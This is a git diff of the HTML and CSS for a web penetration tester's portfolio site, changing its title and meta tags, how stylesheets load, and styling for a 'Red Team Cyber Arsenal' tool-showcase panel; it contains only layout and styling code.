@@ -4,9 +4,9 @@
 <head>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Pratik Khairnar — Certified Ethical Hacker (CEH v13) &amp; VAPT Engineer</title>
+  <title>Pratik Khairnar — Web Penetration Tester (VAPT) | CEH v13</title>
   <meta name="description"
-    content="Official Cybersecurity Portfolio of Pratik Khairnar (@pratik-khairnar-sec) — Certified Ethical Hacker (CEH v13) & Associate Penetration Tester specializing in Web VAPT, OWASP Top 10, OWASP API Security Top 10, ASVS, CVSS v3.1, BOLA/IDOR, and offensive security tooling.">
+    content="Official Cybersecurity Portfolio of Pratik Khairnar (@pratik-khairnar-sec) — Web Penetration Tester (VAPT) &amp; Certified Ethical Hacker (CEH v13) specializing in Web &amp; API VAPT, OWASP Top 10, CVSS v3.1 scoring, and custom offensive security tooling.">
   <meta name="keywords"
     content="Pratik Khairnar, Certified Ethical Hacker, CEH v13, Associate Penetration Tester, VAPT Engineer, Web VAPT, AppSec, API Penetration Testing, OWASP Top 10, OWASP API Top 10, OWASP WSTG v4.2, ASVS v4.0, CVSS v3.1, SANS Top 25, BOLA, IDOR, SQL Injection, XSS, SSRF, Burp Suite Professional, Postman, Nmap, Wireshark, SQLMap, Python Security, CCNA, Pune, Nashik, PCI-DSS, Cyber Security Fresher">
   <meta name="author" content="Pratik Sanjay Khairnar">
@@ -43,7 +43,7 @@
       "https://github.com/pratik-khairnar-sec",
       "https://linkedin.com/in/pratik-khairnar-sec",
       "https://x.com/PratikSec",
-      "https://pratik-khairnar-sec.medium.com/"
+      "https://pratikkhairnarsec.medium.com/"
     ],
     "alumniOf": {
       "@type": "EducationalOrganization",
@@ -56,28 +56,78 @@
   <link rel="icon" type="image/svg+xml"
     href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 64 64'%3E%3Crect width='64' height='64' rx='14' fill='%23000000'/%3E%3Ccircle cx='32' cy='32' r='24' fill='none' stroke='%23dc3545' stroke-width='2.5' stroke-dasharray='4 3'/%3E%3Ccircle cx='32' cy='32' r='10' fill='none' stroke='%23ffffff' stroke-width='2'/%3E%3Ccircle cx='32' cy='32' r='3.5' fill='%23dc3545'/%3E%3C/svg%3E">
 
-  <!-- Stylesheets -->
-  <link rel="stylesheet" href="https://stackpath.bootstrapcdn.com/bootstrap/4.5.2/css/bootstrap.min.css">
-  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.2/css/all.min.css">
+  <!-- Stylesheets (Non-blocking & 100% Core Web Vitals Optimized) -->
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@300;400;500;600;700;800&family=Fira+Code:wght@400;500;600&display=swap" rel="stylesheet">
+  <link rel="preload" as="style" href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&family=Fira+Code:wght@400;500;600&display=swap">
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&family=Fira+Code:wght@400;500;600&display=swap" media="print" onload="this.media='all'">
+  <noscript><link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&family=Fira+Code:wght@400;500;600&display=swap"></noscript>
+  
+  <link rel="preload" as="style" href="https://stackpath.bootstrapcdn.com/bootstrap/4.5.2/css/bootstrap.min.css">
+  <link rel="stylesheet" href="https://stackpath.bootstrapcdn.com/bootstrap/4.5.2/css/bootstrap.min.css" media="print" onload="this.media='all'">
+  <noscript><link rel="stylesheet" href="https://stackpath.bootstrapcdn.com/bootstrap/4.5.2/css/bootstrap.min.css"></noscript>
+
+  <link rel="preload" as="style" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.2/css/all.min.css">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.2/css/all.min.css" media="print" onload="this.media='all'">
+  <noscript><link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.2/css/all.min.css"></noscript>
+
+  <link rel="alternate" type="text/plain" href="llms.txt" title="LLM Agent Context">
+  <link rel="alternate" type="application/json" href="ai-catalog.json" title="AI Agent Directory">
 
   <style>
     /* ==========================================================================
-       Global Reset & Dark Aesthetic (Sandesh Benchmark: Pure Black + Crimson)
+       Global Reset & Dark Aesthetic (High-Contrast Cyber Theme: Pure Black + Crimson)
        ========================================================================== */
-    html,
+    html {
+      height: auto;
+      scroll-behavior: smooth;
+      overflow-x: hidden;
+    }
+
     body {
-      height: 100%;
+      min-height: 100vh;
       margin: 0;
       padding: 0;
-      scroll-behavior: smooth;
       font-family: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-      background-color: #000000;
+      background-color: #07090e;
+      background-image: 
+        radial-gradient(circle at 12% 18%, rgba(220, 53, 69, 0.08) 0%, transparent 45%),
+        radial-gradient(circle at 88% 40%, rgba(220, 53, 69, 0.05) 0%, transparent 45%),
+        radial-gradient(circle at 50% 85%, rgba(220, 53, 69, 0.06) 0%, transparent 50%),
+        linear-gradient(to right, rgba(255, 255, 255, 0.018) 1px, transparent 1px),
+        linear-gradient(to bottom, rgba(255, 255, 255, 0.018) 1px, transparent 1px);
+      background-size: 100% 100%, 100% 100%, 100% 100%, 48px 48px, 48px 48px;
+      background-attachment: fixed;
       color: #ffffff;
-      overflow-x: hidden;
+      overflow-x: clip;
+      position: relative;
       transition: background-color 0.3s ease, color 0.3s ease;
+    }
+
+    /* Ambient Atmosphere Overlay */
+    html {
+      overflow-x: hidden;
+      max-width: 100%;
+    }
+
+    body {
+      overflow-x: clip;
+      max-width: 100%;
+      width: 100%;
+    }
+
+    body::before {
+      content: '';
+      position: fixed;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      width: 100%;
+      height: 100%;
+      pointer-events: none;
+      z-index: 0;
+      background: radial-gradient(ellipse 70% 35% at 50% -10%, rgba(220, 53, 69, 0.12), transparent);
     }
 
     ::-webkit-scrollbar {
@@ -337,7 +387,7 @@
     }
 
     /* ==========================================================================
-       Interactive Rotating Weaponry Wheel (Sandesh Physics)
+       Interactive Rotating Security Capabilities Wheel
        ========================================================================== */
     .wheel-container {
       display: flex;
@@ -477,7 +527,7 @@
     }
 
     /* ==========================================================================
-       About Section (Clean Sandesh 2-Column Standard — ZERO PHOTO)
+       About Section (Professional 2-Column Layout)
        ========================================================================== */
     #about {
       background-color: #121212;
@@ -520,7 +570,7 @@
     }
 
     /* ==========================================================================
-       Skills Section (Sandesh Modern Cards Grid)
+       Skills Section (Modern Cards Grid)
        ========================================================================== */
     #skills {
       background-color: #0a0a0a !important;
@@ -594,40 +644,932 @@
     }
 
     /* ==========================================================================
-       Projects Section (Exact Sandesh Card + Hover Overlay)
+       Red Team Cyber Arsenal & Interactive Tool Inspector Section (High-Tech HUD UI/UX)
        ========================================================================== */
     #projects {
-      background-color: #000000;
-      padding: 95px 0;
+      background-color: #05070a;
+      background-image: 
+        radial-gradient(circle at 15% 20%, rgba(220, 53, 69, 0.09) 0%, transparent 45%),
+        radial-gradient(circle at 85% 80%, rgba(56, 189, 248, 0.05) 0%, transparent 45%),
+        linear-gradient(rgba(255, 255, 255, 0.02) 1px, transparent 1px),
+        linear-gradient(90deg, rgba(255, 255, 255, 0.02) 1px, transparent 1px);
+      background-size: 100% 100%, 100% 100%, 40px 40px, 40px 40px;
+      padding: 100px 0 110px 0;
+      position: relative;
+      overflow: hidden;
     }
 
-    .project-card {
-      background-color: rgba(22, 22, 28, 0.75);
+    #projects::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: 0;
+      right: 0;
+      height: 1px;
+      background: linear-gradient(90deg, transparent, rgba(220, 53, 69, 0.6), transparent);
+    }
+
+    .tactical-kicker {
+      display: inline-flex;
+      align-items: center;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.78rem;
+      letter-spacing: 2px;
+      color: #ff4d61;
+      background: rgba(220, 53, 69, 0.12);
+      border: 1px solid rgba(220, 53, 69, 0.35);
+      padding: 6px 16px;
+      border-radius: 20px;
+      margin-bottom: 14px;
+      text-transform: uppercase;
+      box-shadow: 0 0 15px rgba(220, 53, 69, 0.15);
+    }
+
+    .live-pulse-dot {
+      width: 9px;
+      height: 9px;
+      border-radius: 50%;
+      background: #22c55e;
+      display: inline-block;
+      box-shadow: 0 0 8px #22c55e;
+      animation: livePulse 1.8s infinite;
+    }
+
+    .live-pulse-dot.pulse-red {
+      background: #ff0033;
+      box-shadow: 0 0 10px #ff0033;
+    }
+
+    @keyframes livePulse {
+      0% { transform: scale(0.9); opacity: 0.8; }
+      50% { transform: scale(1.3); opacity: 1; }
+      100% { transform: scale(0.9); opacity: 0.8; }
+    }
+
+    /* Telemetry Strip */
+    .arsenal-telemetry-strip {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: center;
+      gap: 12px 20px;
+      margin-top: 20px;
+      padding: 12px 20px;
+      background: rgba(10, 14, 22, 0.85);
       border: 1px solid rgba(255, 255, 255, 0.08);
-      border-radius: 12px;
-      overflow: hidden;
-      transition: all 0.3s ease;
-      box-shadow: 0 6px 18px rgba(0, 0, 0, 0.4);
+      border-radius: 10px;
+      backdrop-filter: blur(10px);
+      max-width: 1020px;
+      margin-left: auto;
+      margin-right: auto;
+      box-shadow: 0 6px 20px rgba(0, 0, 0, 0.5);
+    }
+
+    .telemetry-chip {
+      font-family: 'Fira Code', monospace;
+      font-size: 0.75rem;
+      display: flex;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .telemetry-label {
+      color: #64748b;
+      font-weight: 500;
+    }
+
+    .telemetry-val {
+      font-weight: 600;
+      letter-spacing: 0.5px;
+    }
+
+    /* Controls Bar */
+    .arsenal-controls-bar {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: center;
+      gap: 16px;
+      margin: 36px auto 26px auto;
+      max-width: 1360px;
+      padding-bottom: 16px;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+    }
+
+    .arsenal-filters {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 8px;
+    }
+
+    .filter-chip {
+      background: rgba(15, 23, 42, 0.75);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      color: #94a3b8;
+      padding: 7px 16px;
+      border-radius: 20px;
+      font-size: 0.82rem;
+      font-weight: 600;
+      cursor: pointer;
+      transition: all 0.25s ease;
+      display: inline-flex;
+      align-items: center;
+      outline: none !important;
+    }
+
+    .filter-chip:hover {
+      background: rgba(220, 53, 69, 0.18);
+      border-color: rgba(220, 53, 69, 0.45);
+      color: #ffffff;
+    }
+
+    .filter-chip.active {
+      background: #dc3545;
+      border-color: #dc3545;
+      color: #ffffff;
+      box-shadow: 0 0 16px rgba(220, 53, 69, 0.45);
+    }
+
+    .chip-count {
+      background: rgba(0, 0, 0, 0.4);
+      padding: 2px 7px;
+      border-radius: 10px;
+      font-size: 0.7rem;
+      margin-left: 6px;
+      font-family: 'Fira Code', monospace;
+    }
+
+    .view-switch-group {
+      display: flex;
+      background: rgba(10, 14, 22, 0.85);
+      border: 1px solid rgba(255, 255, 255, 0.12);
+      border-radius: 20px;
+      padding: 3px;
+    }
+
+    .view-switch-btn {
+      background: transparent;
+      border: none;
+      color: #94a3b8;
+      font-size: 0.8rem;
+      font-weight: 600;
+      padding: 6px 16px;
+      border-radius: 16px;
+      cursor: pointer;
+      transition: all 0.2s ease;
+      outline: none !important;
+    }
+
+    .view-switch-btn.active {
+      background: #dc3545;
+      color: #ffffff;
+      box-shadow: 0 2px 10px rgba(220, 53, 69, 0.4);
+    }
+
+    /* Dossier Layout: Left Deck + Right Console */
+    .arsenal-dossier-layout {
+      display: grid;
+      grid-template-columns: 370px 1fr;
+      gap: 24px;
+      max-width: 1360px;
+      margin: 0 auto;
+      align-items: start;
+    }
+
+    @media (max-width: 991px) {
+      .arsenal-dossier-layout {
+        grid-template-columns: minmax(0, 1fr);
+        width: 100%;
+        max-width: 100%;
+        box-sizing: border-box;
+        gap: 16px;
+      }
+      .arsenal-deck {
+        min-width: 0;
+        width: 100%;
+        max-width: 100%;
+        box-sizing: border-box;
+        max-height: 480px;
+        padding-right: 0;
+      }
+      .arsenal-tool-item {
+        width: 100%;
+        max-width: 100%;
+        box-sizing: border-box;
+        padding: 12px 14px;
+      }
+      .tool-item-top {
+        flex-wrap: wrap;
+        gap: 6px;
+      }
+      .tool-badge-pill {
+        font-size: 0.62rem;
+        white-space: normal;
+        max-width: 100%;
+      }
+      .tool-name-row {
+        flex-wrap: wrap;
+      }
+      .tool-name {
+        font-size: 0.96rem;
+        word-break: break-word;
+      }
+      .tool-tagline {
+        font-size: 0.78rem;
+        white-space: normal;
+      }
+      .tool-micro-chips {
+        flex-wrap: wrap;
+        gap: 4px;
+      }
+      .tool-chip {
+        font-size: 0.65rem;
+        white-space: normal;
+        word-break: break-word;
+      }
+      .arsenal-dossier-console {
+        min-width: 0;
+        width: 100%;
+        max-width: 100%;
+        padding: 18px 14px;
+        min-height: auto;
+        box-sizing: border-box;
+        overflow-x: hidden;
+      }
+      .dossier-header-bar {
+        flex-direction: column;
+        align-items: stretch;
+        gap: 12px;
+      }
+      .dossier-meta-crumb {
+        font-size: 0.68rem;
+        word-break: break-word;
+        white-space: normal;
+      }
+      .dossier-title {
+        font-size: 1.25rem;
+        word-break: break-word;
+      }
+      .dossier-tagline {
+        font-size: 0.84rem;
+      }
+      .dossier-threat-scope {
+        font-size: 0.68rem;
+        white-space: normal;
+        word-break: break-word;
+        max-width: 100%;
+        display: block;
+      }
+      .dossier-action-btns {
+        width: 100%;
+        display: flex;
+        flex-wrap: wrap;
+        gap: 8px;
+      }
+      .arsenal-btn-primary, .arsenal-btn-secondary, .arsenal-btn-cli {
+        font-size: 0.76rem;
+        padding: 7px 12px;
+        flex: 1 1 auto;
+        justify-content: center;
+        text-align: center;
+      }
+      .console-tab-bar {
+        display: flex;
+        overflow-x: auto;
+        white-space: nowrap;
+        flex-wrap: nowrap;
+        -webkit-overflow-scrolling: touch;
+        width: 100%;
+        max-width: 100%;
+        box-sizing: border-box;
+        padding: 4px;
+        scrollbar-width: thin;
+      }
+      .console-tab-btn {
+        white-space: nowrap;
+        flex-shrink: 0;
+        font-size: 0.72rem;
+        padding: 6px 10px;
+      }
+      .attack-flow-box {
+        padding: 12px;
+        box-sizing: border-box;
+      }
+      .attack-flow-title {
+        font-size: 0.68rem;
+        white-space: normal;
+        word-break: break-word;
+      }
+      .attack-flow-steps {
+        width: 100%;
+        flex-direction: column;
+        align-items: stretch;
+        gap: 6px;
+      }
+      .flow-step-node {
+        width: 100%;
+        box-sizing: border-box;
+        justify-content: flex-start;
+      }
+      .flow-arrow-icon {
+        transform: rotate(90deg);
+        align-self: center;
+        margin: 2px 0;
+      }
+      .dossier-breakthrough-box {
+        padding: 12px;
+        box-sizing: border-box;
+      }
+      .breakthrough-text {
+        font-size: 0.82rem;
+        line-height: 1.5;
+      }
+      .dossier-vectors-box {
+        box-sizing: border-box;
+      }
+      .vector-chip {
+        font-size: 0.68rem;
+        white-space: normal;
+        word-break: break-word;
+      }
+      .dossier-specs-row {
+        flex-wrap: wrap;
+        gap: 6px;
+      }
+      .spec-chip {
+        font-size: 0.68rem;
+        white-space: normal;
+        word-break: break-word;
+      }
+      .code-snippet-container {
+        width: 100%;
+        max-width: 100%;
+        box-sizing: border-box;
+      }
+      .code-snippet-pre {
+        overflow-x: auto;
+        white-space: pre;
+        max-width: 100%;
+        box-sizing: border-box;
+        font-size: 0.72rem;
+        padding: 12px;
+      }
+      .term-sandbox-body {
+        font-size: 0.72rem;
+        padding: 10px 12px;
+      }
+      .arsenal-telemetry-strip {
+        padding: 8px 12px;
+        gap: 6px 10px;
+        width: 100%;
+        box-sizing: border-box;
+      }
+      .telemetry-chip {
+        font-size: 0.66rem;
+        flex-wrap: wrap;
+        justify-content: center;
+        text-align: center;
+      }
+      .arsenal-controls-bar {
+        margin: 18px auto 14px auto;
+        gap: 12px;
+        flex-direction: column;
+        align-items: center;
+        width: 100%;
+        box-sizing: border-box;
+      }
+      .arsenal-filters {
+        display: flex;
+        flex-wrap: wrap;
+        justify-content: center;
+        gap: 6px;
+        width: 100%;
+      }
+      .filter-chip {
+        padding: 5px 10px;
+        font-size: 0.74rem;
+      }
+      .view-switch-group {
+        width: 100%;
+        max-width: 320px;
+        justify-content: center;
+      }
+      .view-switch-btn {
+        flex: 1 1 50%;
+        text-align: center;
+        padding: 6px 8px;
+        font-size: 0.72rem;
+      }
+    }
+
+    /* Left Deck */
+    .arsenal-deck {
       display: flex;
       flex-direction: column;
-      height: 100%;
+      gap: 12px;
+      max-height: 820px;
+      overflow-y: auto;
+      padding-right: 6px;
+    }
+
+    .arsenal-deck::-webkit-scrollbar {
+      width: 5px;
+    }
+
+    .arsenal-deck::-webkit-scrollbar-thumb {
+      background: rgba(220, 53, 69, 0.45);
+      border-radius: 3px;
+    }
+
+    .arsenal-tool-item {
+      background: rgba(15, 20, 30, 0.75);
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      border-radius: 10px;
+      padding: 14px 16px;
+      cursor: pointer;
+      transition: all 0.25s cubic-bezier(0.4, 0, 0.2, 1);
       position: relative;
-    }
-
-    .project-card:hover {
-      transform: translateY(-8px);
-      box-shadow: 0 16px 36px rgba(220, 53, 69, 0.25);
-      border-color: rgba(220, 53, 69, 0.35);
-    }
-
-    .project-img-box {
-      height: 195px;
       overflow: hidden;
-      background: #090b10;
-      position: relative;
+      display: block;
+      user-select: none;
     }
 
-    .project-card img {
+    .arsenal-tool-item::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      bottom: 0;
+      left: 0;
+      width: 3px;
+      background: transparent;
+      transition: all 0.25s ease;
+    }
+
+    .arsenal-tool-item:hover {
+      background: rgba(25, 32, 48, 0.9);
+      border-color: rgba(220, 53, 69, 0.35);
+      transform: translateX(4px);
+    }
+
+    .arsenal-tool-item.active {
+      background: linear-gradient(90deg, rgba(220, 53, 69, 0.16) 0%, rgba(15, 20, 30, 0.98) 100%);
+      border-color: rgba(220, 53, 69, 0.7);
+      box-shadow: 0 4px 22px rgba(220, 53, 69, 0.22);
+    }
+
+    .arsenal-tool-item.active::before {
+      background: #dc3545;
+      box-shadow: 0 0 12px #dc3545;
+    }
+
+    .tool-item-top {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-bottom: 6px;
+    }
+
+    .tool-codex-id {
+      font-family: 'Fira Code', monospace;
+      font-size: 0.72rem;
+      color: #38bdf8;
+      letter-spacing: 1px;
+    }
+
+    .tool-badge-pill {
+      font-size: 0.68rem;
+      font-weight: 700;
+      padding: 2px 7px;
+      border-radius: 4px;
+      letter-spacing: 0.5px;
+      text-transform: uppercase;
+    }
+
+    .tool-name-row {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+    }
+
+    .tool-name {
+      font-size: 1.02rem;
+      font-weight: 700;
+      color: #ffffff;
+      margin: 0;
+      transition: color 0.2s ease;
+    }
+
+    .arsenal-tool-item.active .tool-name {
+      color: #ff4d61;
+    }
+
+    .tool-tagline {
+      color: #94a3b8;
+      font-size: 0.8rem;
+      line-height: 1.45;
+      margin: 5px 0 8px 0;
+      display: -webkit-box;
+      -webkit-line-clamp: 2;
+      -webkit-box-orient: vertical;
+      overflow: hidden;
+    }
+
+    .tool-micro-chips {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 4px;
+    }
+
+    .tool-chip {
+      background: rgba(0, 0, 0, 0.45);
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      color: #cbd5e1;
+      font-size: 0.68rem;
+      padding: 1px 6px;
+      border-radius: 3px;
+      font-family: 'Fira Code', monospace;
+    }
+
+    /* Right Console */
+    .arsenal-dossier-console {
+      background: rgba(12, 16, 26, 0.92);
+      border: 1px solid rgba(220, 53, 69, 0.4);
+      border-radius: 14px;
+      box-shadow: 0 10px 45px rgba(0, 0, 0, 0.65), inset 0 0 25px rgba(220, 53, 69, 0.06);
+      padding: 28px;
+      position: relative;
+      backdrop-filter: blur(14px);
+      min-height: 820px;
+    }
+
+    /* No-Image Console Tabs, Attack Flow, and Code Snippets */
+    .console-tab-bar {
+      display: flex;
+      background: rgba(10, 14, 22, 0.95);
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 8px;
+      padding: 4px;
+      gap: 6px;
+      margin-bottom: 20px;
+    }
+
+    .console-tab-btn {
+      background: transparent;
+      border: none;
+      color: #94a3b8;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.8rem;
+      font-weight: 600;
+      padding: 8px 16px;
+      border-radius: 6px;
+      cursor: pointer;
+      transition: all 0.2s ease;
+      display: inline-flex;
+      align-items: center;
+      outline: none !important;
+    }
+
+    .console-tab-btn:hover {
+      color: #ffffff;
+      background: rgba(255, 255, 255, 0.05);
+    }
+
+    .console-tab-btn.active {
+      background: #dc3545;
+      color: #ffffff;
+      box-shadow: 0 2px 10px rgba(220, 53, 69, 0.4);
+    }
+
+    /* Attack Flow Visualizer */
+    .attack-flow-box {
+      background: rgba(15, 23, 42, 0.7);
+      border: 1px solid rgba(255, 255, 255, 0.08);
+      border-radius: 8px;
+      padding: 16px 18px;
+      margin-bottom: 18px;
+    }
+
+    .attack-flow-title {
+      font-family: 'Fira Code', monospace;
+      font-size: 0.74rem;
+      color: #38bdf8;
+      letter-spacing: 1px;
+      text-transform: uppercase;
+      margin-bottom: 12px;
+    }
+
+    .attack-flow-steps {
+      display: flex;
+      flex-wrap: wrap;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .flow-step-node {
+      background: rgba(10, 14, 22, 0.95);
+      border: 1px solid rgba(255, 255, 255, 0.12);
+      border-radius: 6px;
+      padding: 7px 12px;
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      transition: all 0.2s ease;
+    }
+
+    .flow-step-node:hover {
+      border-color: rgba(220, 53, 69, 0.5);
+      transform: translateY(-2px);
+    }
+
+    .flow-step-node.flow-critical {
+      border-color: rgba(220, 53, 69, 0.7);
+      background: rgba(220, 53, 69, 0.12);
+    }
+
+    .step-idx {
+      background: #dc3545;
+      color: #ffffff;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.65rem;
+      font-weight: 700;
+      padding: 1px 5px;
+      border-radius: 3px;
+    }
+
+    .flow-step-node.flow-critical .step-idx {
+      background: #ff0033;
+    }
+
+    .step-name {
+      color: #cbd5e1;
+      font-size: 0.78rem;
+      font-weight: 600;
+    }
+
+    .flow-arrow-icon {
+      color: #64748b;
+      font-size: 0.75rem;
+    }
+
+    /* Code Snippet Box */
+    .code-snippet-container {
+      background: #06090e;
+      border: 1px solid rgba(255, 255, 255, 0.1);
+      border-radius: 8px;
+      overflow: hidden;
+      box-shadow: inset 0 2px 10px rgba(0, 0, 0, 0.8);
+      margin-bottom: 18px;
+    }
+
+    .code-snippet-bar {
+      background: #0d131d;
+      padding: 8px 14px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+    }
+
+    .code-snippet-lang {
+      font-family: 'Fira Code', monospace;
+      font-size: 0.74rem;
+      color: #38bdf8;
+      font-weight: 600;
+    }
+
+    .code-copy-btn {
+      background: transparent;
+      border: 1px solid rgba(255, 255, 255, 0.2);
+      color: #cbd5e1;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.72rem;
+      padding: 2px 8px;
+      border-radius: 4px;
+      cursor: pointer;
+      transition: all 0.2s ease;
+    }
+
+    .code-copy-btn:hover {
+      background: #dc3545;
+      color: #ffffff;
+      border-color: #dc3545;
+    }
+
+    .code-snippet-pre {
+      margin: 0;
+      padding: 16px;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.8rem;
+      line-height: 1.6;
+      color: #e2e8f0;
+      background: transparent;
+      max-height: 380px;
+      overflow-y: auto;
+      white-space: pre;
+    }
+
+    .code-snippet-pre::-webkit-scrollbar {
+      width: 5px;
+      height: 5px;
+    }
+
+    .code-snippet-pre::-webkit-scrollbar-thumb {
+      background: rgba(255, 255, 255, 0.15);
+      border-radius: 3px;
+    }
+
+    body.light-mode .console-tab-bar {
+      background: #f1f5f9;
+      border-color: rgba(0, 0, 0, 0.1);
+    }
+
+    body.light-mode .console-tab-btn {
+      color: #475569;
+    }
+
+    body.light-mode .console-tab-btn.active {
+      background: #dc3545;
+      color: #ffffff;
+    }
+
+    body.light-mode .attack-flow-box {
+      background: #f8fafc;
+      border-color: rgba(0, 0, 0, 0.08);
+    }
+
+    body.light-mode .flow-step-node {
+      background: #ffffff;
+      border-color: rgba(0, 0, 0, 0.1);
+    }
+
+    body.light-mode .step-name {
+      color: #0f172a;
+    }
+
+    body.light-mode .code-snippet-container {
+      background: #0f172a;
+    }
+
+    /* Corner Crosshairs */
+    .hud-crosshair {
+      position: absolute;
+      width: 14px;
+      height: 14px;
+      border-color: #dc3545;
+      pointer-events: none;
+    }
+    .hud-ch-tl { top: 6px; left: 6px; border-top: 2px solid; border-left: 2px solid; }
+    .hud-ch-tr { top: 6px; right: 6px; border-top: 2px solid; border-right: 2px solid; }
+    .hud-ch-bl { bottom: 6px; left: 6px; border-bottom: 2px solid; border-left: 2px solid; }
+    .hud-ch-br { bottom: 6px; right: 6px; border-bottom: 2px solid; border-right: 2px solid; }
+
+    /* Console Header */
+    .dossier-header-bar {
+      display: flex;
+      flex-wrap: wrap;
+      justify-content: space-between;
+      align-items: flex-start;
+      gap: 16px;
+      margin-bottom: 20px;
+      padding-bottom: 18px;
+      border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+    }
+
+    .dossier-meta-crumb {
+      font-family: 'Fira Code', monospace;
+      font-size: 0.75rem;
+      color: #38bdf8;
+      letter-spacing: 1px;
+      margin-bottom: 4px;
+    }
+
+    .dossier-title {
+      font-size: 1.7rem;
+      font-weight: 800;
+      color: #ffffff;
+      margin: 0;
+      display: flex;
+      align-items: center;
+      gap: 12px;
+      flex-wrap: wrap;
+    }
+
+    .dossier-tagline {
+      color: #94a3b8;
+      font-size: 0.95rem;
+      margin: 6px 0 0 0;
+      line-height: 1.5;
+    }
+
+    .dossier-threat-scope {
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.74rem;
+      color: #fbbf24;
+      background: rgba(251, 191, 36, 0.1);
+      border: 1px solid rgba(251, 191, 36, 0.3);
+      padding: 4px 10px;
+      border-radius: 4px;
+      margin-top: 10px;
+    }
+
+    .dossier-action-btns {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 10px;
+      align-items: center;
+    }
+
+    .arsenal-btn-primary {
+      background: #dc3545;
+      color: #ffffff !important;
+      font-weight: 700;
+      font-size: 0.85rem;
+      padding: 9px 18px;
+      border-radius: 8px;
+      text-decoration: none !important;
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      box-shadow: 0 4px 14px rgba(220, 53, 69, 0.45);
+      transition: all 0.25s ease;
+      border: none;
+    }
+
+    .arsenal-btn-primary:hover {
+      background: #ef4444;
+      transform: translateY(-2px);
+      box-shadow: 0 6px 22px rgba(220, 53, 69, 0.65);
+    }
+
+    .arsenal-btn-secondary {
+      background: rgba(255, 255, 255, 0.05);
+      border: 1px solid rgba(255, 255, 255, 0.15);
+      color: #ffffff !important;
+      font-weight: 600;
+      font-size: 0.85rem;
+      padding: 8px 16px;
+      border-radius: 8px;
+      text-decoration: none !important;
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      transition: all 0.25s ease;
+    }
+
+    .arsenal-btn-secondary:hover {
+      background: rgba(255, 255, 255, 0.14);
+      border-color: #ffffff;
+      transform: translateY(-2px);
+    }
+
+    .arsenal-btn-cli {
+      background: rgba(15, 23, 42, 0.95);
+      border: 1px solid rgba(56, 189, 248, 0.35);
+      color: #38bdf8 !important;
+      font-family: 'Fira Code', monospace;
+      font-size: 0.78rem;
+      padding: 8px 14px;
+      border-radius: 8px;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      gap: 6px;
+      transition: all 0.2s ease;
+    }
+
+    .arsenal-btn-cli:hover {
+      background: rgba(56, 189, 248, 0.18);
+      border-color: #38bdf8;
+    }
+
+    /* Viewport & Visual Box */
+    .dossier-viewport-box {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 20px;
+      margin-bottom: 22px;
+    }
+
+    @media (max-width: 991px) {
+      .dossier-viewport-box {
+        grid-template-columns: 1fr;
+      }
+    }
+
+    .viewport-img-frame {
+      position: relative;
+      height: 250px;
+      border-radius: 10px;
+      overflow: hidden;
+      background: #020408;
+      border: 1px solid rgba(255, 255, 255, 0.12);
+      box-shadow: 0 6px 24px rgba(0, 0, 0, 0.75);
+      cursor: pointer;
+    }
+
+    .viewport-img-frame img {
       width: 100%;
       height: 100%;
       object-fit: cover;
@@ -635,97 +1577,563 @@
       transition: transform 0.4s ease;
     }
 
-    .project-card:hover img {
-      transform: scale(1.06);
+    .viewport-img-frame:hover img {
+      transform: scale(1.04);
     }
 
-    .project-card .card-body {
-      padding: 1.25rem;
+    /* CRT Scanlines Overlay */
+    .crt-overlay {
+      position: absolute;
+      top: 0;
+      left: 0;
+      right: 0;
+      bottom: 0;
+      pointer-events: none;
+      background: linear-gradient(rgba(18, 16, 16, 0) 50%, rgba(0, 0, 0, 0.35) 50%), linear-gradient(90deg, rgba(255, 0, 0, 0.04), rgba(0, 255, 0, 0.01), rgba(0, 0, 255, 0.04));
